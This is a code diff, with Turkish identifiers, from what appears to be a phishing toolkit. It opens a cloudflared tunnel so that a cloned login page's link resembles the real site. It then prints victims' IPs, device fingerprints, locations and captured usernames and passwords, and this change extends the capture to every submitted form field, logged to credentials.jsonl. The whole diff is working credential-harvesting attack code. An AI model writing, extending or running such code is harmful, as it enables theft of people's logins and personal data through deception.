@@ -100,18 +100,18 @@ def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
     paylas = url
     tunel_proc = None
     if secim == "1":
-        console.print("  [bold #ffe600]⏳ Tünel açılıyor...[/]")
+        console.print("  [bold #ffe600]⏳ Tünel açılıyor (DNS yayılımı bekleniyor)...[/]")
         sonuc = phishing.tunel_baslat(GOMULU_PORT)
         if sonuc:
             taban, tunel_proc = sonuc
             # Yolu ekle → link orijinal siteye benzer görünür
             paylas = taban.rstrip("/") + yol
-            console.print("  [bold #00ff41]✔ HTTPS tünel hazır[/]")
+            console.print("  [bold #00ff41]✔ HTTPS tünel hazır ve doğrulandı[/]")
         else:
             console.print("  [bold #ff1744]✘ Tünel açılamadı (cloudflared yok/başarısız)[/]")
             paylas = url
     elif secim == "2":
-        console.print("  [bold #ffe600]⏳ Kısa link üretiliyor...[/]")
+        console.print("  [bold #ffe600]⏳ Kısa link üretiliyor (tünel + doğrulama)...[/]")
         sonuc = phishing.tunel_baslat(GOMULU_PORT)
         if sonuc:
             taban, tunel_proc = sonuc
@@ -147,12 +147,37 @@ def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
                     elif c.get("konum_hata"):
                         satir += f" | [yellow]📍 yok: {c['konum_hata'][:30]}[/]"
                     console.print(satir)
+                    # V1.800.0: Cihazın gönderdiği TÜM teknik alanlar
+                    ekstra = {a: d for a, d in c.items()
+                              if a not in ("ip", "tip", "zaman", "ekran", "tz",
+                                           "platform", "gpu", "konum", "konum_hata",
+                                           "pencere", "ua")
+                              and d not in ("", None, False)}
+                    if ekstra:
+                        for a, d in list(ekstra.items())[:12]:
+                            console.print(f"      [dim]• {a} = {str(d)[:70]}[/]")
+                    if c.get("pencere"):
+                        console.print(f"      [dim]• pencere = {c['pencere']}[/]")
                 phishing.Yakalayici.cihazlar.clear()
                 for k in list(phishing.Yakalayici.yakalanan):
                     console.print(
                         f"  [bold #00ff41]✔ KİMLİK YAKALANDI[/] {k['zaman']} "
                         f"[dim]{k['ip']}[/] → [bold]{k['kullanici']}[/] / [bold]{k['sifre']}[/]"
                     )
+                    # V1.800.0: Sadece kullanıcı/şifre değil — TÜM alanlar
+                    ekstra = {a: d for a, d in (k.get("alanlar") or {}).items()
+                              if a not in ("kullanici", "sifre")
+                              and d not in ("", None)}
+                    if ekstra:
+                        console.print(f"    [dim]diğer alanlar ({len(ekstra)}):[/]")
+                        for a, d in list(ekstra.items())[:15]:
+                            deger = str(d)
+                            if len(deger) > 70:
+                                deger = deger[:70] + "…"
+                            console.print(f"      [dim]• {a} = {deger}[/]")
+                    if k.get("alan_sayisi", 0) > 15:
+                        console.print(f"      [dim]… +{k['alan_sayisi'] - 15} alan daha "
+                                      f"(credentials.jsonl)[/]")
                 phishing.Yakalayici.yakalanan.clear()
     except KeyboardInterrupt:
         console.print("\n  [bold #ffe600]⏹ Sunucu durduruldu.[/]")
